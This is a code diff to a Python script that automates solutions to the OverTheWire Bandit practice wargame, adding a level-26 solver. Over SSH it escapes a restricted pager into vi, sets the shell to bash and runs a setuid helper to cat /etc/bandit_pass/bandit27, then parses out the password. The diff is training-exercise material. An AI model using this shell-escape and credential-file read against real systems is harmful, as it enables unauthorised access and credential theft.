@@ -1,7 +1,8 @@
 
 from pathlib import Path
 import sys
-from typing import Optional
+import time
+from typing import Optional, override
 from paramiko.client import SSHClient, AutoAddPolicy
 from paramiko.ssh_exception import AuthenticationException
 
@@ -14,7 +15,7 @@ SOLVER_SCRIPT_DIR = "solver_scripts"
 HOSTNAME = "bandit.labs.overthewire.org"
 PORT = 2220
 
-PRIVATE_KEY_LEVELS = {14,17}
+PRIVATE_KEY_LEVELS = {14,17,26}
 
 # If a level takes more than 2 or 3 seconds to finish, better the user knows that
 UNUSUALLY_LONG_LEVELS = {23: 60}
@@ -101,3 +102,60 @@ class Solver:
             return PrivateKey(next_level, raw_auth)
 
         return Password(next_level, raw_auth)
+
+
+class SpecialSolver26(Solver):
+
+    def __init__(self, auth_method: AuthenticationMethod, current_level: int = 0, hostname=HOSTNAME, port=PORT, ssh_client: SSHClient | None = None):
+        super().__init__(auth_method, current_level, hostname, port, ssh_client)
+
+    @override
+    def solve(self):
+        client = self._ssh_client
+        auth = self._auth_method
+        next_level = self.current_level + 1
+
+        try:
+            client.connect(
+                hostname=self._hostname,
+                port=self._port,
+                username=self._level_user,
+                look_for_keys=False,
+                allow_agent=False,
+                **auth.paramiko_kwargs
+            )
+        except AuthenticationException:
+            print(f"ERROR: Authentication into level {self.current_level} (bandit{self.current_level}) failed. Please check authentication method or solution to previous problem.")
+            raise
+
+        channel = client.invoke_shell(term='linux', width=80, height=5)
+        time.sleep(2)
+        
+        channel.send(b'v')
+        channel.send(b':set shell=/bin/bash\r:!echo Password $(./bandit27-do cat /etc/bandit_pass/bandit27)\r')
+
+        output = b''
+        while channel.recv_ready():
+            output += channel.recv(1024)
+            time.sleep(0.1) # apparently mandatory sleep needed for the server to catch up
+
+        haystack = output.decode('utf-8')
+        divided_haystack = haystack.split('\r\n')
+        password = ""
+        for needle in reversed(divided_haystack):
+            if needle.strip().startswith("Password"):
+                password = needle.split()[1]
+                break
+
+
+        channel.close()
+        client.close()
+
+
+        next_level = self.current_level + 1
+        return Password(next_level, password)
+
+
+
+    
+    
